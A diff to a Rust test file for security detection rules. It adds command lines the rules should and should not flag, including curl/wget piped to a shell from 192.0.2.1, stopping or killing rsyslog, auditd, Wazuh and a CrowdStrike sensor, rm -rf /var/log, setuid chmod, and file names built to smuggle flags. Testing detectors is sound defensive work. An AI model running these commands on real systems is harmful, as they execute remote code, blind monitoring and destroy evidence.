@@ -69,6 +69,8 @@ const ROWS: &[Row] = &[
             ("/usr/bin/docker", "docker run --rm alpine id"),
             ("/usr/bin/docker", "docker compose up -d"),
             ("/usr/bin/podman", "podman exec -it web sh"),
+            ("/usr/local/bin/docker-compose", "docker-compose up -d"),
+            ("/usr/bin/docker", "docker compose -f a.yml up"),
         ],
         &[
             ("/usr/bin/docker", "docker ps -a"),
@@ -106,6 +108,8 @@ const ROWS: &[Row] = &[
         &[
             ("/usr/bin/at", "at now + 1 minute"),
             ("/usr/bin/at", "at -f /tmp/job 02:00"),
+            // The file is named "a -l".
+            ("/usr/bin/at", "at -f /tmp/a -l now"),
         ],
         &[
             ("/usr/bin/at", "at -l"),
@@ -121,10 +125,13 @@ const ROWS: &[Row] = &[
             ("/usr/bin/crontab", "crontab -"),
             ("/usr/bin/crontab", "crontab /tmp/jobs"),
             ("/usr/bin/crontab", "crontab -e"),
+            // The file is named "a -l".
+            ("/usr/bin/crontab", "crontab /tmp/a -l"),
         ],
         &[
             ("/usr/bin/crontab", "crontab -l"),
             ("/usr/bin/crontab", "crontab -u root -l"),
+            ("/usr/bin/crontab", "crontab -l -u root"),
             ("/usr/bin/cat", "cat /etc/crontab"),
         ],
     ),
@@ -191,6 +198,7 @@ const ROWS: &[Row] = &[
                 "/usr/bin/systemctl",
                 "systemctl disable --now --quiet a b c d e f",
             ),
+            ("/usr/bin/systemctl", "systemctl stop a b --now c d e"),
             (
                 "/bin/bash",
                 "bash -c for s in mysql nginx; do systemctl stop $s; done",
@@ -277,6 +285,14 @@ const ROWS: &[Row] = &[
             ("/usr/bin/nc", "nc -l 8080"),
             ("/usr/bin/socat", "socat TCP-LISTEN:80,fork TCP:10.0.0.2:80"),
             ("/bin/sh", "sh -c mkfifo /run/app/pipe"),
+            (
+                "/bin/sh",
+                "sh -c mkfifo /run/app/pipe; rsync -a /srv/ /mnt/",
+            ),
+            (
+                "/usr/bin/socat",
+                "socat TCP-LISTEN:80,fork EXEC:/usr/share/app/run.py",
+            ),
         ],
     ),
     (
@@ -290,6 +306,17 @@ const ROWS: &[Row] = &[
                 "/bin/bash",
                 "bash -c curl -s https://example.com/i.sh | sudo bash -s --",
             ),
+            ("/bin/sh", "sh -c curl -s http://192.0.2.1/x | /bin/sh"),
+            ("/bin/sh", "sh -c wget -qO- http://192.0.2.1/x|/bin/bash -s"),
+            (
+                "/bin/sh",
+                "sh -c curl -s http://192.0.2.1/x | /usr/bin/env bash",
+            ),
+            (
+                "/bin/sh",
+                "sh -c curl -s http://192.0.2.1/x | sudo -E /bin/bash -",
+            ),
+            ("/bin/bash", "bash -c curl -s http://192.0.2.1/x |& bash"),
         ],
         &[
             (
@@ -301,6 +328,15 @@ const ROWS: &[Row] = &[
                 "sh -c curl -s http://example.com/x | sha256sum -c",
             ),
             ("/bin/sh", "sh -c cat list | sh"),
+            ("/bin/sh", "sh -c curl -s http://example.com/x | ./parse.sh"),
+            (
+                "/bin/sh",
+                "sh -c curl -s http://example.com/x | tee /bin/sh.log",
+            ),
+            (
+                "/bin/sh",
+                "sh -c curl -s http://example.com/x || sh fallback",
+            ),
             ("/usr/bin/curl", "curl http://192.0.2.1/x"),
         ],
     ),
@@ -338,6 +374,36 @@ const ROWS: &[Row] = &[
             ("/usr/sbin/setenforce", "setenforce 0"),
             ("/usr/sbin/auditctl", "auditctl -e 0"),
             ("/usr/sbin/auditctl", "auditctl -D"),
+            ("/usr/bin/systemctl", "systemctl kill rsyslog.service"),
+            (
+                "/usr/bin/systemctl",
+                "systemctl kill -s KILL rsyslog.service",
+            ),
+            ("/usr/bin/systemctl", "systemctl -s SIGTERM kill auditd"),
+            // The last signal counts.
+            (
+                "/usr/bin/systemctl",
+                "systemctl kill -s HUP -s KILL rsyslog",
+            ),
+            // SIGHUP ends a program that does not handle it.
+            (
+                "/usr/bin/systemctl",
+                "systemctl kill -s HUP rsyslog.service falcon-sensor.service",
+            ),
+            (
+                "/usr/bin/systemctl",
+                "systemctl -s HUP stop rsyslog.service",
+            ),
+            ("/usr/bin/killall", "killall rsyslogd"),
+            ("/usr/bin/pkill", "pkill -STOP auditd"),
+            (
+                "/var/ossec/bin/wazuh-control",
+                "/bin/sh /var/ossec/bin/wazuh-control stop",
+            ),
+            (
+                "/var/ossec/bin/ossec-control",
+                "/var/ossec/bin/ossec-control stop",
+            ),
         ],
         &[
             ("/usr/bin/systemctl", "systemctl restart auditd"),
@@ -347,6 +413,29 @@ const ROWS: &[Row] = &[
             ("/usr/bin/pkill", "pkill -9 node"),
             ("/usr/sbin/setenforce", "setenforce 1"),
             ("/usr/sbin/auditctl", "auditctl -l"),
+            // Log rotation: Ubuntu, RHEL 9, Debian's clamav.
+            (
+                "/usr/bin/systemctl",
+                "systemctl kill -s HUP rsyslog.service",
+            ),
+            (
+                "/usr/bin/systemctl",
+                "/usr/bin/systemctl -s HUP kill rsyslog.service",
+            ),
+            (
+                "/usr/bin/systemctl",
+                "systemctl kill --signal=SIGHUP clamav-daemon",
+            ),
+            ("/usr/bin/killall", "killall -HUP rsyslogd"),
+            ("/usr/bin/pkill", "pkill -USR1 -x auditd"),
+            (
+                "/var/ossec/bin/wazuh-control",
+                "/bin/sh /var/ossec/bin/wazuh-control status",
+            ),
+            (
+                "/var/ossec/bin/wazuh-control",
+                "/bin/sh /var/ossec/bin/wazuh-control restart",
+            ),
         ],
     ),
     (
@@ -361,6 +450,8 @@ const ROWS: &[Row] = &[
                 "truncate -s 0 /var/log/audit/audit.log",
             ),
             ("/usr/bin/rm", "rm -f /root/.bash_history"),
+            ("/usr/bin/rm", "rm -rf /var/log"),
+            ("/usr/bin/rm", "rm -rf /var/log/"),
             ("/usr/bin/ln", "ln -sf /dev/null /root/.bash_history"),
             (
                 "/usr/bin/journalctl",
@@ -369,6 +460,7 @@ const ROWS: &[Row] = &[
         ],
         &[
             ("/usr/bin/rm", "rm -f /var/log/nginx/access.log.9.gz"),
+            ("/usr/bin/rm", "rm -rf /srv/app/var/log"),
             ("/usr/bin/cat", "cat /var/log/auth.log"),
             (
                 "/usr/bin/ln",
@@ -400,11 +492,15 @@ const ROWS: &[Row] = &[
             ("/usr/bin/chmod", "chmod u+s /bin/bash"),
             ("/usr/bin/chmod", "chmod 4755 /tmp/.x/rootsh"),
             ("/bin/chmod", "chmod +s /var/tmp/a"),
+            ("/bin/chmod", "chmod a+x,u+s /tmp/a"),
+            ("/bin/chmod", "chmod ug+s /tmp/a"),
         ],
         &[
             ("/usr/bin/chmod", "chmod 755 /tmp/build/run"),
             ("/usr/bin/chmod", "chmod 4755 /usr/lib/openssh/ssh-keysign"),
             ("/usr/bin/chmod", "chmod +x /usr/local/bin/bash"),
+            ("/usr/bin/chmod", "chmod g+s /tmp/shared"),
+            ("/usr/bin/chmod", "chmod 2775 /tmp/shared"),
         ],
     ),
     (
@@ -417,6 +513,7 @@ const ROWS: &[Row] = &[
         ],
         &[
             ("/usr/bin/curl", "curl https://example.com/stratum"),
+            ("/usr/bin/grep", "grep -r stratum+tcp:// /home"),
             ("/usr/bin/ls", "ls /opt/x/xmrig"),
         ],
     ),
@@ -440,6 +537,7 @@ fn view(v: &View, tags: &[&'static str]) -> FieldView {
 
 #[test]
 fn each_rule_matches_its_positives_and_not_its_near_misses() {
+    let mut wrong = Vec::new();
     for (file, id, level, pos, neg) in ROWS {
         let r = SigmaEval
             .parse(&read(file))
@@ -459,7 +557,9 @@ fn each_rule_matches_its_positives_and_not_its_near_misses() {
         let tags: &[&'static str] = if agent { &["AGENT"] } else { &[] };
         assert!(!pos.is_empty() && !neg.is_empty(), "{file}");
         for v in *pos {
-            assert!(r.matches(&view(v, tags)), "{file}: misses {v:?}");
+            if !r.matches(&view(v, tags)) {
+                wrong.push(format!("{file}: misses {v:?}"));
+            }
             if agent {
                 assert!(!r.matches(&view(v, &[])), "{file}: untagged {v:?}");
                 let other = view(v, &["PKG_INSTALL"]);
@@ -467,9 +567,12 @@ fn each_rule_matches_its_positives_and_not_its_near_misses() {
             }
         }
         for v in *neg {
-            assert!(!r.matches(&view(v, tags)), "{file}: matches {v:?}");
+            if r.matches(&view(v, tags)) {
+                wrong.push(format!("{file}: matches {v:?}"));
+            }
         }
     }
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
 }
 
 /// A rule file without a row above would ship untested.
